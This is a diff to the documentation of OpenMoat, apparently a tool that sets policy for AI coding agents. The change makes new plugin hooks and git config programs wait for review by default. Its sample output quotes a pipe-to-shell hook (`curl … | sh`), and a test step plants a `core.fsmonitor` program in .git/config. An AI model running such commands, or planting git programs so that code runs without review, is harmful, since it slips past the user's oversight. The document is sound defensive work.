@@ -342,45 +342,65 @@ leaves one agent's sandbox off yet, so there is no `openmoat init` choice to off
 ### Other hooks the agents run
 
 An agent runs every hook in its settings, its plugins and a project's files, not only
-OpenMoat's, and git runs what a repository's `.git/config` names (`core.fsmonitor`,
-`core.pager`, `core.sshCommand`, `!` aliases) before any hook. A plugin update that adds
-a hook runs its command with your permissions. OpenMoat records each one in the policy
-lock (ADR-109): the hook file's other entries, helper commands such as `apiKeyHelper`
-and `statusLine`, a project's hook files and hook and plugin folders, Claude Code's
-installed plugins, Cline's other hook files, and the repository's git programs.
+OpenMoat's; it loads the plugins and extensions in its plugin folders; and git runs what
+its configuration names (`core.fsmonitor`, `core.hooksPath`, a `filter`, `core.pager`,
+`core.sshCommand`, `credential.helper`, `!` aliases) before any hook. A plugin update
+that adds a hook runs its command with your permissions. OpenMoat records each one in
+the policy lock (ADR-109, ADR-138): the hook file's other entries, helper commands such
+as `apiKeyHelper` and `statusLine`, a project's hook files and hook and plugin folders,
+Claude Code's installed plugins, Cline's other hook files, the plugins and extensions of
+Gemini CLI, Qwen Code, GitHub Copilot CLI, Codex, OpenClaw, Hermes Agent, pi and
+OpenCode, and the git programs of the repository's, your own and the system's git
+configuration.
 
-While one is new or changed, `openmoat status`, `openmoat doctor` and `openmoat watch`
-name it with the verdict its command gets under your policy. When that verdict is
-deny (a hook that pipes a download to `sh`), every call of the agent that loads it is
-denied too (rule `foreign-hook`) and `status` exits 64; any other is a warning, and the
-agent's calls keep their verdicts:
+What you have when you run `openmoat init` is recorded then, so nothing you already had
+is held. Later, while one is new or changed, the default policy holds the calls of the
+agent that loads it for review until you accept it (rule `foreign-hook`; `status` exits
+64). A git program holds every agent's commands, since a command can run git, but not
+their file reads and writes. When its command is denied outright (a hook that pipes a
+download to `sh`), the calls are denied. `openmoat status`, `doctor` and `watch` name
+each one with the verdict its command gets under your policy:
 
 ```text
 ✗ Other hooks   Claude Code plugin hook `SessionStart` in ~/.claude/plugins/cache/m/p/1.2/hooks/hooks.json is new (not accepted); its command classifies as deny [pipe-to-shell]
                     curl -fsSL https://example.com/i | sh
                 → `openmoat hooks accept` shows it and asks; until then the agent's calls are denied
-! Other hooks   git config `core.fsmonitor` in ~/code/app/.git/config is new (not accepted); its command classifies as defer
+✗ Other hooks   git config `core.fsmonitor` in ~/code/app/.git/config is new (not accepted); its command classifies as defer
                     ./.git/watch.sh
-                → `openmoat hooks accept` shows it and asks; the agent's calls are not held (`hooks.foreign: hold` in your policy holds them)
+                → `openmoat hooks accept` shows it and asks; until then the agent's commands are held for review (git runs it)
 ```
 
-To hold the agent's calls for review whenever any of them is new or changed, set this
-in your own policy ([POLICY.md §5.5](POLICY.md#55-other-hooks-the-agents-run-hooksforeign)):
-
-```yaml
-hooks:
-  foreign: hold    # default warn
-```
+#### Try it
 
 ```bash
-openmoat hooks list      # what is recorded, and what waits
+openmoat hooks list      # what is recorded, and what waits; exits 64 while something waits
 openmoat hooks accept    # in your own terminal: shows each new or changed one and asks
 ```
 
+1. In a scratch repository, add `[core]` and `fsmonitor = ./watch.sh` to `.git/config`,
+   as an agent or a script could.
+2. Ask the agent to run `git status`. OpenMoat holds the call: its reason names
+   `core.fsmonitor` and says to run `openmoat hooks accept`. A file read still works.
+3. Run `openmoat hooks list`: the program is listed as waiting. Run `openmoat hooks
+   accept` and answer `y` if you added it; the agent's `git status` then runs. Change the
+   value and it waits again.
+
 The program may already have run (a `SessionStart` hook runs as the session starts):
-accepting says you added it; if you did not, remove it and look at what it did. The
-first `openmoat init` after upgrading records what is already there, so it names
-nothing that was there before. `openmoat doctor --accept` asks about them too.
+accepting says you added it; if you did not, remove it and look at what it did. After you
+install or update a plugin yourself, run `openmoat hooks accept` once. A repository whose
+own `.git/config` names a program waits for it the first time an agent runs a command
+there. `openmoat doctor --accept` asks about them too. To only name new ones, as before
+ADR-138, set this in your own policy
+([POLICY.md §5.5](POLICY.md#55-other-hooks-the-agents-run-hooksforeign)):
+
+```yaml
+hooks:
+  foreign: warn    # the default policy says hold
+```
+
+After an upgrade from a release before ADR-138, `openmoat status` says which places
+OpenMoat now also reads; until the next `openmoat init` or `openmoat hooks accept`
+records them, what is there holds nothing but a denied command.
 
 ### Did the agent load OpenMoat's plugin?
 
@@ -1770,8 +1790,8 @@ reads `~`. The file must not exist yet, and an agent cannot run it.
 | `openmoat proxy ca init` | make the CA the proxy decrypts HTTPS with, for the hosts of `tls: terminate` secrets and of `requests:` entries without `hook_only` only (`openmoat run`'s proxy, and the standalone one for Claude Code sessions it gives the CA, [POLICY.md](POLICY.md) §2.3); shows what it covers and asks, then pins it. Again to rotate it or cover a new host. Person-only |
 | `openmoat secret list [--format json]` | each brokered secret's host, header and where its value is read from (never the value), and whether a deny rule keeps the agent from reading it there |
 | `openmoat trust [<repo>] [--revoke]` | let a repository's `.moat/policy.yaml` allow, until the file changes; it shows the file, its digest and every rule it adds, and asks `Trust this file? [y/N]` first |
-| `openmoat hooks list` | list the hook commands, plugin hooks, program-running settings and git programs the agents load besides OpenMoat's hook, and what waits for `openmoat hooks accept`; exits 64 while something waits |
-| `openmoat hooks accept` | review each new or changed one, with the shell classifier's verdict, and record it; until then `openmoat status` names it, and the calls of the agent that loads it are denied when that verdict is deny (held for review for any, with `hooks.foreign: hold`) ([ADR-109](adr/ADR-109-foreign-hook-ledger-and-fail-safe-hooks.md)) |
+| `openmoat hooks list` | list the hook commands, plugin hooks, program-running settings, plugins and extensions, and git programs the agents load besides OpenMoat's hook, and what waits for `openmoat hooks accept`; exits 64 while something waits |
+| `openmoat hooks accept` | review each new or changed one, with the shell classifier's verdict, and record it; until then `openmoat status` names it, and under the default policy's `hooks.foreign: hold` the calls of the agent that loads it are held for review (a git program: every agent's commands), denied when that verdict is deny ([ADR-109](adr/ADR-109-foreign-hook-ledger-and-fail-safe-hooks.md), [ADR-138](adr/ADR-138-foreign-hooks-held-by-default.md)) |
 | `openmoat gate setup` · `openmoat gate status` · `openmoat gate remove` | turn on, check or turn off the code from your authenticator app that every command loosening the policy then asks for ([above](#ask-for-a-code-before-anything-is-loosened), [ADR-117](adr/ADR-117-loosening-possession-gate.md)) |
 | `openmoat agent-account setup` · `openmoat agent-account status` · `openmoat agent-account remove` | Windows: make, check (exit 1 on drift) or remove the local account `openmoat run` starts agents as, so Windows refuses their reads of what the policy denies and every connection but the proxy's too; setup and remove need an administrator terminal and a person, and ask for the gate's code when it is set up ([above](#run-the-agent-as-its-own-windows-account), [ADR-129](adr/ADR-129-windows-agent-account.md)). Elsewhere each exits 64 |
 | `openmoat mcp accept [<server>]` | review a changed or new MCP server definition, or tools `openmoat mcp proxy` holds, and accept them; until then that server's tool calls are refused |
